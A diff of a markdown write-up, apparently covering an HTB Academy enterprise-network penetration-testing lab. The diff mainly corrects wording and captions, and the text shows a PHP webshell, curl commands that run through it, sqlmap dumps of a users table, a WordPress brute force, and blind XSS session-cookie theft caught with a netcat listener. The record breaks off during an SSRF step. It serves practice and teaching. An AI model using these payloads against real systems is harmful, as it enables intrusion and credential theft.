@@ -66,7 +66,7 @@ then pasting the configuration modification, and save and exit with ctrl+x.
 Throughout the module this process would be called 'initial configuration'
 
 ![Figure 1.1 — Lab execution and output verification (Page 1)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p001_01.png)
-*_Figure 1.1 — Lab execution and output verification (Page 1)_*
+*Figure 1.1 — Lab execution and output verification (Page 1)*
 
 
 ### External Information Gathering
@@ -81,7 +81,7 @@ Throughout the module this process would be called 'initial configuration'
 First, we will need do initial configuration on vhost
 'inlanefreight.local' and the target IP.
 
-Now lets run nmap to check for any non-standard services, we will use the
+Now let's run nmap to check for any non-standard services, we will use the
 command:
 ```bash
 sudo nmap --open inlanefreight.local -p 1-10000
@@ -90,7 +90,7 @@ where our target of course is 'inlanefreight.local' (which we linked to the targ
 machine IP), scanning for the first 1000 ports, displaying what of them are
 open:
 
-Lets inspect it further with the command:
+Let's inspect it further with the command:
 ```bash
 sudo nmap inlanefreight.local --open -p 1-10000 -A -oA
 ```
@@ -99,7 +99,7 @@ saving the output in an output file called 'inlanefreight_ept_tcp_all_svc', as t
 output result is way way too much long and noicy, here is a small sample of it:
 
 ![Figure 2.1 — Lab execution and output verification (Page 2)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p002_01.jpg)
-*_Figure 2.1 — Lab execution and output verification (Page 2)_*
+*Figure 2.1 — Lab execution and output verification (Page 2)*
 
 
 #### Technical Methodology & Exploit Execution:
@@ -113,16 +113,16 @@ k 1 -nr
 And we have the answer here as 'unknown banner'.
 
 ![Figure 3.1 — Lab execution and output verification (Page 3)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p003_01.jpg)
-*_Figure 3.1 — Lab execution and output verification (Page 3)_*
+*Figure 3.1 — Lab execution and output verification (Page 3)*
 
 ![Figure 3.2 — Lab execution and output verification (Page 3)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p003_02.jpg)
-*_Figure 3.2 — Lab execution and output verification (Page 3)_*
+*Figure 3.2 — Lab execution and output verification (Page 3)*
 
 ![Figure 3.3 — Lab execution and output verification (Page 3)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p003_03.png)
-*_Figure 3.3 — Lab execution and output verification (Page 3)_*
+*Figure 3.3 — Lab execution and output verification (Page 3)*
 
 ![Figure 3.4 — Lab execution and output verification (Page 3)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p003_04.jpg)
-*_Figure 3.4 — Lab execution and output verification (Page 3)_*
+*Figure 3.4 — Lab execution and output verification (Page 3)*
 
 
 > **Lab Question (Page 4)**: Perform a DNS Zone Transfer against the target and find a flag. Submit the flag value as your answer (flag format: HTB{ }).
@@ -140,13 +140,23 @@ dig axfr inlanefreight.local @inlanefreight.local
 
 We can see the flag under the subdomain 'flag.inlanefreight.local'
 
-Question: What is the FQDN of the associated subdomain?
-Answer: flag.inlanefreight.local
-Method: see above.
+> **Lab Question**: What is the FQDN of the associated subdomain?
+>
+> **Flag / Answer**: `flag.inlanefreight.local`
+{: .prompt-info }
 
-Question: Perform vhost discovery. What additional vhost exists? (one word)
-Answer: monitoring
-Method: we will run the command
+#### Technical Methodology & Exploit Execution:
+
+See above.
+
+> **Lab Question**: Perform vhost discovery. What additional vhost exists? (one word)
+>
+> **Flag / Answer**: `monitoring`
+{: .prompt-info }
+
+#### Technical Methodology & Exploit Execution:
+
+We will run the command
 ```bash
 ffuf -w /usr/share/seclists/Discovery/DNS/namelist.txt:FUZZ
 -u http://inlanefreight.local/ -H
@@ -157,7 +167,7 @@ which is built in, in the box in the path
 '/usr/share/seclists/Discovery/DNS/namelist.txt':
 
 ![Figure 4.1 — Lab execution and output verification (Page 4)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p004_01.jpg)
-*_Figure 4.1 — Lab execution and output verification (Page 4)_*
+*Figure 4.1 — Lab execution and output verification (Page 4)*
 
 
 ### Service Enumeration & Exploitation
@@ -175,10 +185,10 @@ and on the credentials we will enter 'anonymous' for username and blank
 password:
 
 ![Figure 5.1 — Lab execution and output verification (Page 5)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p005_01.jpg)
-*_Figure 5.1 — Lab execution and output verification (Page 5)_*
+*Figure 5.1 — Lab execution and output verification (Page 5)*
 
 ![Figure 5.2 — Lab execution and output verification (Page 5)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p005_02.jpg)
-*_Figure 5.2 — Lab execution and output verification (Page 5)_*
+*Figure 5.2 — Lab execution and output verification (Page 5)*
 
 
 #### Technical Methodology & Exploit Execution:
@@ -186,13 +196,13 @@ password:
 get flag.txt
 
 
-Lets exit the ftp server, and cat the flag we had just downloaded:
+Let's exit the ftp server, and cat the flag we had just downloaded:
 
 ![Figure 6.1 — Lab execution and output verification (Page 6)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p006_01.jpg)
-*_Figure 6.1 — Lab execution and output verification (Page 6)_*
+*Figure 6.1 — Lab execution and output verification (Page 6)*
 
 ![Figure 6.2 — Lab execution and output verification (Page 6)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p006_02.jpg)
-*_Figure 6.2 — Lab execution and output verification (Page 6)_*
+*Figure 6.2 — Lab execution and output verification (Page 6)*
 
 
 ### Web Enumeration & Exploitation
@@ -206,44 +216,44 @@ Lets exit the ftp server, and cat the flag we had just downloaded:
 
 First, we will need do initial configuration on vhost
 'careers.inlanefreight.local' and the target IP .
-When its done, lets enter in the pwnbox browser the URL:
+When its done, let's enter in the pwnbox browser the URL:
 'http://careers.inlanefreight.local'
 
 
-lets create an account:
+let's create an account:
 
 
-Then lets login to it
+Then let's login to it
 
 ![Figure 7.1 — Lab execution and output verification (Page 7)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p007_01.jpg)
-*_Figure 7.1 — Lab execution and output verification (Page 7)_*
+*Figure 7.1 — Lab execution and output verification (Page 7)*
 
 ![Figure 7.2 — Lab execution and output verification (Page 7)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p007_02.jpg)
-*_Figure 7.2 — Lab execution and output verification (Page 7)_*
+*Figure 7.2 — Lab execution and output verification (Page 7)*
 
 ![Figure 7.3 — Lab execution and output verification (Page 7)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p007_03.jpg)
-*_Figure 7.3 — Lab execution and output verification (Page 7)_*
+*Figure 7.3 — Lab execution and output verification (Page 7)*
 
 
 And now when are logged in:
 
 Here are the main dashboard of our user, pay attention that our user was
 assigned the 'id' parameter of '9' .
-Now – IDOR attack means 'Insecure Direct Object Reference', so lets try to
-change the ID value to something else.. lets say 1:
+Now – IDOR attack means 'Insecure Direct Object Reference', so let's try to
+change the ID value to something else.. let's say 1:
 
 We got the job list of another user! (note, it will not work without registering
 first to our own user).
-After some trial and error, lets try id=4:
+After some trial and error, let's try id=4:
 
 ![Figure 8.1 — Lab execution and output verification (Page 8)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p008_01.jpg)
-*_Figure 8.1 — Lab execution and output verification (Page 8)_*
+*Figure 8.1 — Lab execution and output verification (Page 8)*
 
 ![Figure 8.2 — Lab execution and output verification (Page 8)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p008_02.jpg)
-*_Figure 8.2 — Lab execution and output verification (Page 8)_*
+*Figure 8.2 — Lab execution and output verification (Page 8)*
 
 ![Figure 8.3 — Lab execution and output verification (Page 8)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p008_03.jpg)
-*_Figure 8.3 — Lab execution and output verification (Page 8)_*
+*Figure 8.3 — Lab execution and output verification (Page 8)*
 
 
 > **Lab Question (Page 9)**: Exploit the HTTP verb tampering vulnerability to find a flag. Submit the flag value as your answer (flag format: HTB{}).
@@ -256,13 +266,12 @@ After some trial and error, lets try id=4:
 First, we will need do initial configuration on vhost
 'dev.inlanefreight.local' and the target IP .
 
-Now, lets use 'gobuster' to enumerate the domain for pages, we will use the
+Now, let's use 'gobuster' to enumerate the domain for pages, we will use the
 wordlist 'common.txt' in '/usr/share/seclists/Discovery/Web-
 Content/common.txt' built in in the pwnbox.
 We will use the command:
 ```bash
-gobuster dir -u http://dev.inlanefreight.local -w
-/usr/share/seclists/Discovery/Web-Content/common.txt -x .php
+gobuster dir -u http://dev.inlanefreight.local -w /usr/share/seclists/Discovery/Web-Content/common.txt -x .php
 -t 300
 ```
 where dev.inlanefreight.local is our vhost of course:
@@ -271,118 +280,121 @@ where dev.inlanefreight.local is our vhost of course:
 *
 
 ![Figure 9.1 — Lab execution and output verification (Page 9)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p009_01.jpg)
-*_Figure 9.1 — Lab execution and output verification (Page 9)_*
+*Figure 9.1 — Lab execution and output verification (Page 9)*
 
 ![Figure 9.2 — Lab execution and output verification (Page 9)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p009_02.jpg)
-*_Figure 9.2 — Lab execution and output verification (Page 9)_*
+*Figure 9.2 — Lab execution and output verification (Page 9)*
 
 
-Lets attempt to enter the 'upload.php' page, the status code is 200 so we
+Let's attempt to enter the 'upload.php' page, the status code is 200 so we
 should succeed:
 
 We got '403 forbidden' response, which contradict the gobuster 'upload.php'
 status code '200' response.
 We need to examine the page further.
-Lets use the web investigation and analysis tool 'burpsuite':
+Let's use the web investigation and analysis tool 'burpsuite':
 burpsuite
 when entering, a burpsuite window will open, select 'next' and 'start' until we
 see the burpsuite main dashboard:
 
-Lets go to 'proxy'  →  'open browser:
+Let's go to 'proxy'  →  'open browser:
 
 ![Figure 10.1 — Lab execution and output verification (Page 10)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p010_01.jpg)
-*_Figure 10.1 — Lab execution and output verification (Page 10)_*
+*Figure 10.1 — Lab execution and output verification (Page 10)*
 
 ![Figure 10.2 — Lab execution and output verification (Page 10)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p010_02.jpg)
-*_Figure 10.2 — Lab execution and output verification (Page 10)_*
+*Figure 10.2 — Lab execution and output verification (Page 10)*
 
 ![Figure 10.3 — Lab execution and output verification (Page 10)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p010_03.jpg)
-*_Figure 10.3 — Lab execution and output verification (Page 10)_*
+*Figure 10.3 — Lab execution and output verification (Page 10)*
 
 
 A specialized burpsuite browser will be opened:
 
-Lets enter it the URL 'http://dev.inlanefreight.local/upload.php':
+Let's enter it the URL 'http://dev.inlanefreight.local/upload.php':
 The proxy window got the http request to that URL:
 
-Lets right click on the request, and send it to a repeater:
+Let's right click on the request, and send it to a repeater:
 
 ![Figure 11.1 — Lab execution and output verification (Page 11)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p011_01.jpg)
-*_Figure 11.1 — Lab execution and output verification (Page 11)_*
+*Figure 11.1 — Lab execution and output verification (Page 11)*
 
 ![Figure 11.2 — Lab execution and output verification (Page 11)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p011_02.png)
-*_Figure 11.2 — Lab execution and output verification (Page 11)_*
+*Figure 11.2 — Lab execution and output verification (Page 11)*
 
 ![Figure 11.3 — Lab execution and output verification (Page 11)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p011_03.png)
-*_Figure 11.3 — Lab execution and output verification (Page 11)_*
+*Figure 11.3 — Lab execution and output verification (Page 11)*
 
 ![Figure 11.4 — Lab execution and output verification (Page 11)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p011_04.jpg)
-*_Figure 11.4 — Lab execution and output verification (Page 11)_*
+*Figure 11.4 — Lab execution and output verification (Page 11)*
 
 
 Then we open the request in the repeater:
 
 
-Now the request in the repeater, lets hit send:
+Now the request in the repeater, let's hit send:
 
 Here is the response, and the '403 Forbidden'
-Lets change the 'GET' status code in the request to 'OPTIONS':
+Let's change the 'GET' status code in the request to 'OPTIONS':
 
 The 'OPTIONS' status code tells us, among others, what kind of status codes
 the server accepts,
 In this case its: 'GET' , 'POST' , 'PUT' , 'TRACK' , 'OPTIONS'.
-The relevant status for our case is 'TRACK'. Lets try it:
+The relevant status for our case is 'TRACK'. Let's try it:
 
 ![Figure 12.1 — Lab execution and output verification (Page 12)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p012_01.jpg)
-*_Figure 12.1 — Lab execution and output verification (Page 12)_*
+*Figure 12.1 — Lab execution and output verification (Page 12)*
 
 ![Figure 12.2 — Lab execution and output verification (Page 12)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p012_02.jpg)
-*_Figure 12.2 — Lab execution and output verification (Page 12)_*
+*Figure 12.2 — Lab execution and output verification (Page 12)*
 
 ![Figure 12.3 — Lab execution and output verification (Page 12)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p012_03.jpg)
-*_Figure 12.3 — Lab execution and output verification (Page 12)_*
+*Figure 12.3 — Lab execution and output verification (Page 12)*
 
 
 We can see in the response the property: 'X-Custom-IP-Autorization' , which
 value is '172.18.0.1' – not our IP .
 
-Lets in the request, set the property to '127.0.0.1' (localhost):
+Let's in the request, set the property to '127.0.0.1' (localhost):
 
 * *
 
-It seems we got a proper successful reponse.
-Lets right click on the response window, and select 'Show response in browser':
+It seems we got a proper successful response.
+Let's right click on the response window, and select 'Show response in browser':
 
 ![Figure 13.1 — Lab execution and output verification (Page 13)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p013_01.jpg)
-*_Figure 13.1 — Lab execution and output verification (Page 13)_*
+*Figure 13.1 — Lab execution and output verification (Page 13)*
 
 ![Figure 13.2 — Lab execution and output verification (Page 13)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p013_02.jpg)
-*_Figure 13.2 — Lab execution and output verification (Page 13)_*
+*Figure 13.2 — Lab execution and output verification (Page 13)*
 
 ![Figure 13.3 — Lab execution and output verification (Page 13)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p013_03.jpg)
-*_Figure 13.3 — Lab execution and output verification (Page 13)_*
+*Figure 13.3 — Lab execution and output verification (Page 13)*
 
 
-We will get a window providing us a URL to paste in the burpsuite speciailized
+We will get a window providing us a URL to paste in the burpsuite specialized
 browser:
 
 
 It seems a file upload page.
-Before we select 'Browse' to upload file selection, lets run the commands:
+Before we select 'Browse' to upload file selection, let's run the commands:
+
+```bash
 touch webshell.php
+```
 
 ```bash
 echo '<?php system($_GET['cmd']); ?>' > webshell.php
 ```
 
 ![Figure 14.1 — Lab execution and output verification (Page 14)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p014_01.png)
-*_Figure 14.1 — Lab execution and output verification (Page 14)_*
+*Figure 14.1 — Lab execution and output verification (Page 14)*
 
 ![Figure 14.2 — Lab execution and output verification (Page 14)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p014_02.jpg)
-*_Figure 14.2 — Lab execution and output verification (Page 14)_*
+*Figure 14.2 — Lab execution and output verification (Page 14)*
 
 ![Figure 14.3 — Lab execution and output verification (Page 14)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p014_03.png)
-*_Figure 14.3 — Lab execution and output verification (Page 14)_*
+*Figure 14.3 — Lab execution and output verification (Page 14)*
 
 
 to create php reverse webshell file called 'webshell.php':
@@ -397,57 +409,60 @@ The default option is 'Custom Files' . Select 'All Files', and then select
 'webshell.php' – our created webshell file. Then – select 'Submit':
 
 It seems the webserver doesn't accepts '.php' files.
-Lets try again, this time – with burpsuite interceptor ON.
+Let's try again, this time – with burpsuite interceptor ON.
 Here is the upload request:
 
 ![Figure 15.1 — Lab execution and output verification (Page 15)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p015_01.jpg)
-*_Figure 15.1 — Lab execution and output verification (Page 15)_*
+*Figure 15.1 — Lab execution and output verification (Page 15)*
 
 ![Figure 15.2 — Lab execution and output verification (Page 15)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p015_02.jpg)
-*_Figure 15.2 — Lab execution and output verification (Page 15)_*
+*Figure 15.2 — Lab execution and output verification (Page 15)*
 
 ![Figure 15.3 — Lab execution and output verification (Page 15)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p015_03.jpg)
-*_Figure 15.3 — Lab execution and output verification (Page 15)_*
+*Figure 15.3 — Lab execution and output verification (Page 15)*
 
 
 #### Technical Methodology & Exploit Execution:
 
+```bash
 curl
+```
+
 `http://dev.inlanefreight.local/uploads/webshell.php?cmd=id`
 
 ![Figure 16.1 — Lab execution and output verification (Page 16)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p016_01.png)
-*_Figure 16.1 — Lab execution and output verification (Page 16)_*
+*Figure 16.1 — Lab execution and output verification (Page 16)*
 
 ![Figure 16.2 — Lab execution and output verification (Page 16)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p016_02.jpg)
-*_Figure 16.2 — Lab execution and output verification (Page 16)_*
+*Figure 16.2 — Lab execution and output verification (Page 16)*
 
 ![Figure 16.3 — Lab execution and output verification (Page 16)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p016_03.jpg)
-*_Figure 16.3 — Lab execution and output verification (Page 16)_*
+*Figure 16.3 — Lab execution and output verification (Page 16)*
 
 ![Figure 16.4 — Lab execution and output verification (Page 16)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p016_04.jpg)
-*_Figure 16.4 — Lab execution and output verification (Page 16)_*
+*Figure 16.4 — Lab execution and output verification (Page 16)*
 
 
-Ok, the flag will be in '../flag.txt', lets confirm:
+Ok, the flag will be in '../flag.txt', let's confirm:
 ```bash
 curl http://dev.inlanefreight.local/uploads/webshell.php?cmd=ls%20..
 ```
 the '%20'  is the URL encoding for space, so we effectively run the command 'ls
 ..' – check the content of the parent directory.
 
-Here is the flag, lets get it:
+Here is the flag, let's get it:
 ```bash
 curl http://dev.inlanefreight.local/uploads/webshell.php?cmd=cat%20../flag.txt
 ```
 
 ![Figure 17.1 — Lab execution and output verification (Page 17)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p017_01.jpg)
-*_Figure 17.1 — Lab execution and output verification (Page 17)_*
+*Figure 17.1 — Lab execution and output verification (Page 17)*
 
 ![Figure 17.2 — Lab execution and output verification (Page 17)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p017_02.jpg)
-*_Figure 17.2 — Lab execution and output verification (Page 17)_*
+*Figure 17.2 — Lab execution and output verification (Page 17)*
 
 ![Figure 17.3 — Lab execution and output verification (Page 17)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p017_03.jpg)
-*_Figure 17.3 — Lab execution and output verification (Page 17)_*
+*Figure 17.3 — Lab execution and output verification (Page 17)*
 
 
 > **Lab Question (Page 18)**: Exploit the WordPress instance and find a flag in the web root. Submit the flag value as your answer (flag format: HTB{}).
@@ -475,7 +490,7 @@ wpscan to enumarate the wordpress based website:
 *
 
 We found the username 'ilfreightwp'.
-Next – lets download this password list for brute force (we call it
+Next – let's download this password list for brute force (we call it
 passwords.txt), and we run the command:
 ```bash
 sudo wpscan --url http://ir.inlanefreight.local -P
@@ -483,10 +498,10 @@ passwords.txt -U ilfreightwp
 ```
 
 ![Figure 18.1 — Lab execution and output verification (Page 18)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p018_01.jpg)
-*_Figure 18.1 — Lab execution and output verification (Page 18)_*
+*Figure 18.1 — Lab execution and output verification (Page 18)*
 
 ![Figure 18.2 — Lab execution and output verification (Page 18)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p018_02.jpg)
-*_Figure 18.2 — Lab execution and output verification (Page 18)_*
+*Figure 18.2 — Lab execution and output verification (Page 18)*
 
 
 #### Technical Methodology & Exploit Execution:
@@ -496,13 +511,13 @@ in it
 
 When done we can run webshell and use it to get the flag.
 They said the flag is at 'web root' , which means '/var/www/html':
-So lets enter in the browser:
+So let's enter in the browser:
 
 ![Figure 19.1 — Lab execution and output verification (Page 19)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p019_01.jpg)
-*_Figure 19.1 — Lab execution and output verification (Page 19)_*
+*Figure 19.1 — Lab execution and output verification (Page 19)*
 
 ![Figure 19.2 — Lab execution and output verification (Page 19)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p019_02.png)
-*_Figure 19.2 — Lab execution and output verification (Page 19)_*
+*Figure 19.2 — Lab execution and output verification (Page 19)*
 
 
 > **Lab Question (Page 20)**: Enumerate the "status" database and retrieve the password for the "Flag" user. Submit the value as your answer.
@@ -515,18 +530,18 @@ So lets enter in the browser:
 First, we will need do initial configuration on vhost
 'status.inlanefreight.local' and the target IP .
 
-Now, lets open burpsuite:
+Now, let's open burpsuite:
 burpsuite
 go to 'proxy' , open burpsuite browser (interceptor off), go in it to
 'http://status.inlanefreight.local/'.
-then – we set the interceptor on, and enter some input in the input box (lets
+then – we set the interceptor on, and enter some input in the input box (let's
 say ''':
 
 ![Figure 20.1 — Lab execution and output verification (Page 20)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p020_01.jpg)
-*_Figure 20.1 — Lab execution and output verification (Page 20)_*
+*Figure 20.1 — Lab execution and output verification (Page 20)*
 
 ![Figure 20.2 — Lab execution and output verification (Page 20)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p020_02.png)
-*_Figure 20.2 — Lab execution and output verification (Page 20)_*
+*Figure 20.2 — Lab execution and output verification (Page 20)*
 
 
 #### Technical Methodology & Exploit Execution:
@@ -538,40 +553,40 @@ select 'Y' whenever a selection request appears, for this command and all
 following commands.
 
 The output confirms the target machine indeed uses 'MySQL'.
-Good, lets continue with databased enumeration within the MySQL:
+Good, let's continue with databased enumeration within the MySQL:
 ```bash
 sqlmap -r sqli.txt --dbms=mysql --dbs
 ```
 
 ![Figure 21.1 — Lab execution and output verification (Page 21)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p021_01.jpg)
-*_Figure 21.1 — Lab execution and output verification (Page 21)_*
+*Figure 21.1 — Lab execution and output verification (Page 21)*
 
 ![Figure 21.2 — Lab execution and output verification (Page 21)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p021_02.png)
-*_Figure 21.2 — Lab execution and output verification (Page 21)_*
+*Figure 21.2 — Lab execution and output verification (Page 21)*
 
 ![Figure 21.3 — Lab execution and output verification (Page 21)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p021_03.jpg)
-*_Figure 21.3 — Lab execution and output verification (Page 21)_*
+*Figure 21.3 — Lab execution and output verification (Page 21)*
 
 
-Output shows that there is a database named 'status' , lets check it:
+Output shows that there is a database named 'status' , let's check it:
 ```bash
 sqlmap -r sqli.txt --dbms=mysql -D status --tables
 ```
 
 
-There are 2 tables in 'status' database, lets check the 'users' table:
+There are 2 tables in 'status' database, let's check the 'users' table:
 ```bash
 sqlmap -r sqli.txt --dbms=mysql -D status -T users --dump
 ```
 
 ![Figure 22.1 — Lab execution and output verification (Page 22)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p022_01.jpg)
-*_Figure 22.1 — Lab execution and output verification (Page 22)_*
+*Figure 22.1 — Lab execution and output verification (Page 22)*
 
 ![Figure 22.2 — Lab execution and output verification (Page 22)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p022_02.jpg)
-*_Figure 22.2 — Lab execution and output verification (Page 22)_*
+*Figure 22.2 — Lab execution and output verification (Page 22)*
 
 ![Figure 22.3 — Lab execution and output verification (Page 22)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p022_03.jpg)
-*_Figure 22.3 — Lab execution and output verification (Page 22)_*
+*Figure 22.3 — Lab execution and output verification (Page 22)*
 
 
 > **Lab Question (Page 23)**: Steal an admin's session cookie and gain access to the support ticketing queue. Submit the flag value for the "John" user as your answer .
@@ -583,7 +598,7 @@ sqlmap -r sqli.txt --dbms=mysql -D status -T users --dump
 
 First, we will need do initial configuration on vhost
 'support.inlanefreight.local' and the target IP .
-Lets enter the website:
+Let's enter the website:
 `http://support.inlanefreight.local/`
 
 
@@ -592,10 +607,10 @@ It gets us to
 `http://support.inlanefreight.local/ticket.php`
 
 ![Figure 23.1 — Lab execution and output verification (Page 23)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p023_01.jpg)
-*_Figure 23.1 — Lab execution and output verification (Page 23)_*
+*Figure 23.1 — Lab execution and output verification (Page 23)*
 
 ![Figure 23.2 — Lab execution and output verification (Page 23)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p023_02.png)
-*_Figure 23.2 — Lab execution and output verification (Page 23)_*
+*Figure 23.2 — Lab execution and output verification (Page 23)*
 
 
 The first 4 fields values are irrelevant, but on the Message field we put:
@@ -604,7 +619,7 @@ The first 4 fields values are irrelevant, but on the Message field we put:
 ```
 It will launch an attack called 'blind cross scripting' and deliver to a listener the
 value 'TESTING_THIS'.
-Before we hit 'send', first lets initiate netcat listener:
+Before we hit 'send', first let's initiate netcat listener:
 ```bash
 nc -lnvp 4444
 ```
@@ -612,13 +627,13 @@ nc -lnvp 4444
 now we press 'SEND':
 
 ![Figure 24.1 — Lab execution and output verification (Page 24)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p024_01.jpg)
-*_Figure 24.1 — Lab execution and output verification (Page 24)_*
+*Figure 24.1 — Lab execution and output verification (Page 24)*
 
 ![Figure 24.2 — Lab execution and output verification (Page 24)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p024_02.jpg)
-*_Figure 24.2 — Lab execution and output verification (Page 24)_*
+*Figure 24.2 — Lab execution and output verification (Page 24)*
 
 ![Figure 24.3 — Lab execution and output verification (Page 24)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p024_03.jpg)
-*_Figure 24.3 — Lab execution and output verification (Page 24)_*
+*Figure 24.3 — Lab execution and output verification (Page 24)*
 
 
 Here it is, the testing works.
@@ -639,10 +654,10 @@ fclose($file);
 ?>
 
 ![Figure 25.1 — Lab execution and output verification (Page 25)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p025_01.jpg)
-*_Figure 25.1 — Lab execution and output verification (Page 25)_*
+*Figure 25.1 — Lab execution and output verification (Page 25)*
 
 ![Figure 25.2 — Lab execution and output verification (Page 25)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p025_02.jpg)
-*_Figure 25.2 — Lab execution and output verification (Page 25)_*
+*Figure 25.2 — Lab execution and output verification (Page 25)*
 
 
 #### Technical Methodology & Exploit Execution:
@@ -661,16 +676,16 @@ And we submit another ticket, where in the 'Message' field the content is:
 And SEND..
 
 ![Figure 26.1 — Lab execution and output verification (Page 26)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p026_01.jpg)
-*_Figure 26.1 — Lab execution and output verification (Page 26)_*
+*Figure 26.1 — Lab execution and output verification (Page 26)*
 
 ![Figure 26.2 — Lab execution and output verification (Page 26)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p026_02.jpg)
-*_Figure 26.2 — Lab execution and output verification (Page 26)_*
+*Figure 26.2 — Lab execution and output verification (Page 26)*
 
 ![Figure 26.3 — Lab execution and output verification (Page 26)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p026_03.jpg)
-*_Figure 26.3 — Lab execution and output verification (Page 26)_*
+*Figure 26.3 — Lab execution and output verification (Page 26)*
 
 
-Here is the session cookie. Lets insert it to the website cookies editor:
+Here is the session cookie. Let's insert it to the website cookies editor:
 ** note – when I tried it at first, I had an issue with 'first party isolation'.
 Follow those steps to disable it:
 
@@ -679,16 +694,16 @@ And make sure this is set to false:
 And restart the browser. **
 
 ![Figure 27.1 — Lab execution and output verification (Page 27)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p027_01.jpg)
-*_Figure 27.1 — Lab execution and output verification (Page 27)_*
+*Figure 27.1 — Lab execution and output verification (Page 27)*
 
 ![Figure 27.2 — Lab execution and output verification (Page 27)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p027_02.png)
-*_Figure 27.2 — Lab execution and output verification (Page 27)_*
+*Figure 27.2 — Lab execution and output verification (Page 27)*
 
 ![Figure 27.3 — Lab execution and output verification (Page 27)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p027_03.png)
-*_Figure 27.3 — Lab execution and output verification (Page 27)_*
+*Figure 27.3 — Lab execution and output verification (Page 27)*
 
 
-Lets open again the browser on the vhost website:
+Let's open again the browser on the vhost website:
 
 And we insert the found admin's session cookie.
 Then – enter login:
@@ -696,13 +711,13 @@ Then – enter login:
 We will get to the admin's dashboard, with all the user's data:
 
 ![Figure 28.1 — Lab execution and output verification (Page 28)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p028_01.jpg)
-*_Figure 28.1 — Lab execution and output verification (Page 28)_*
+*Figure 28.1 — Lab execution and output verification (Page 28)*
 
 ![Figure 28.2 — Lab execution and output verification (Page 28)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p028_02.jpg)
-*_Figure 28.2 — Lab execution and output verification (Page 28)_*
+*Figure 28.2 — Lab execution and output verification (Page 28)*
 
 ![Figure 28.3 — Lab execution and output verification (Page 28)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p028_03.jpg)
-*_Figure 28.3 — Lab execution and output verification (Page 28)_*
+*Figure 28.3 — Lab execution and output verification (Page 28)*
 
 
 > **Lab Question (Page 29)**: Use the SSRF to Local File Read vulnerability to find a flag. Submit the flag value as your answer (flag format: HTB{}).
@@ -715,30 +730,30 @@ We will get to the admin's dashboard, with all the user's data:
 First, we will need do initial configuration on vhost
 'tracking.inlanefreight.local' and the target IP .
 
-Now lets go to the website:
+Now let's go to the website:
 
 It looks that we can enter a tracking number, for example entering '5':
 
-Ok.. lets try entering non-number value:
+Ok.. let's try entering non-number value:
 
 ![Figure 29.1 — Lab execution and output verification (Page 29)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p029_01.jpg)
-*_Figure 29.1 — Lab execution and output verification (Page 29)_*
+*Figure 29.1 — Lab execution and output verification (Page 29)*
 
 ![Figure 29.2 — Lab execution and output verification (Page 29)](/assets/images/posts/htb-academy/attacking-enterprise-networks/p029_02.png)
